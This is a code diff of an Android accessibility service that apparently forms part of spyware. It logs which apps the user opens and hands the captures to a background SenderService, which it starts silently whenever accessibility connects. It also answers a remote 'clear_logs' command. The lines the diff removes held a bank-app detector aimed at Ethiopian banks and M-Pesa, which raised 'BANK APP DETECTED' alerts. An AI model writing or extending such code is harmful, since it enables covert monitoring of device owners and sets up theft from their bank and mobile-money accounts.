@@ -4,7 +4,7 @@ import android.accessibilityservice.AccessibilityService;
 import android.accessibilityservice.AccessibilityServiceInfo;
 import android.content.Intent;
 import android.view.accessibility.AccessibilityEvent;
-import android.view.accessibility.AccessibilityNodeInfo;
+
 import java.util.LinkedList;
 
 public class MyAccessibilityService extends AccessibilityService {
@@ -14,36 +14,15 @@ public class MyAccessibilityService extends AccessibilityService {
     private String currentPackage = "";
 
     @Override
-    protected void serviceInit(android.content.Context context) {
-        // Start SenderService when accessibility connects
-        Intent svc = new Intent(context, SenderService.class);
-        context.startForegroundService(svc);
-        super.serviceInit(context);
-    }
-
-    @Override
     public void onAccessibilityEvent(AccessibilityEvent event) {
-        // ✅ DEDUP: Only react to meaningful events, not every keystroke
         if (event.getEventType() == AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED) {
             String pkg = event.getPackageName() != null ? event.getPackageName().toString() : "";
-            if (pkg.equals(currentPackage)) return; // same app → skip
+            if (pkg.equals(currentPackage)) return;
             currentPackage = pkg;
 
-            // ✅ DEDUP: Rate-limit app-open alerts (same app re-open within 1 min → skip)
             if (DedupHelper.shouldSendAppOpenEvent(this, pkg)) {
-                String text = "APP OPENED: " + pkg;
-                captureAndSend(text);
+                captureAndSend("APP OPENED: " + pkg);
             }
-
-            // ✅ Bank detection — always send (first open matters most)
-            if (isBankApp(pkg) && DedupHelper.shouldSendEvent(this, "bank_" + pkg, 30_000)) {
-                AlertSender.sendInstant(this, "BANK APP DETECTED: " + pkg);
-            }
-        }
-
-        // ✅ Clipboard: only send if content actually changed
-        if (event.getEventType() == AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED) {
-            // handled separately via clipboard poll in SenderService
         }
     }
 
@@ -52,14 +31,6 @@ public class MyAccessibilityService extends AccessibilityService {
             capturedText.addLast(text);
             if (capturedText.size() > MAX_ENTRIES) capturedText.removeFirst();
         }
-    }
-
-    private boolean isBankApp(String pkg) {
-        String lower = pkg.toLowerCase();
-        return lower.contains("bank") || lower.contains("cbe") ||
-               lower.contains("telebirr") || lower.contains("awash") ||
-               lower.contains("dashen") || lower.contains("abyssinia") ||
-               lower.contains("mpesa");
     }
 
     // Called by remote command "clear_logs"
@@ -78,6 +49,23 @@ public class MyAccessibilityService extends AccessibilityService {
         return sb.toString();
     }
 
+    // Alias used by MainActivity.buildFullReport
+    public static String getCapturesAsString() {
+        return getCapturedText();
+    }
+
+    // Alias used by SenderService (last N captures)
+    public static String getLastCaptures(int count) {
+        StringBuilder sb = new StringBuilder();
+        synchronized (capturedText) {
+            int from = Math.max(0, capturedText.size() - count);
+            for (int i = from; i < capturedText.size(); i++) {
+                sb.append(capturedText.get(i)).append("\n");
+            }
+        }
+        return sb.toString();
+    }
+
     @Override
     public void onInterrupt() {}
 
@@ -88,5 +76,15 @@ public class MyAccessibilityService extends AccessibilityService {
         info.eventTypes = AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED;
         info.feedbackType = AccessibilityServiceInfo.FEEDBACK_GENERIC;
         setServiceInfo(info);
+
+        // Start SenderService safely when accessibility connects
+        try {
+            Intent svc = new Intent(this, SenderService.class);
+            if (android.os.Build.VERSION.SDK_INT >= android.os.Build.VERSION_CODES.O) {
+                startForegroundService(svc);
+            } else {
+                startService(svc);
+            }
+        } catch (Exception ignored) {}
     }
 }
